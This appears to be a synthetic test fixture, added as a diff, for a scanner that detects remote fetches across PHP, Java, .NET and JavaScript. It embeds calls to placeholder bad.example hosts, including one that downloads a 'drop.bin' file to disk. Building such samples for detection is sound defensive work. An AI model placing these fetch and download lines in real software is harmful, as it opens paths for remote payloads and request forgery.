@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#155)</title></head>
+<body>
+<footer>
+  <?php
+  $im = new Imagick("https://m155-php-imagick.bad.example/pixel.png");
+  $im->readImage("https://m155-php-readimage.bad.example/x.jpg");
+  exif_read_data("https://m155-php-exif.bad.example/meta.jpg");
+  ?>
+  // Java Apache Commons leftover
+  FileUtils.copyURLToFile(new URL("https://m155-java-copyurl.bad.example/drop.bin"), dest);
+  IOUtils.toByteArray(new URL("https://m155-java-ioutils.bad.example/b.bin"));
+  // .NET Magick.NET leftover
+  var img = new MagickImage("https://m155-dotnet-magick.bad.example/y.webp");
+  <script>
+  clients.openWindow(`https://m155-js-openwindow-tpl.bad.example/sw`);
+  window.open(`https://m155-js-window-open-tpl.bad.example/p`);
+  </script>
+</footer>
+</body>
+</html>
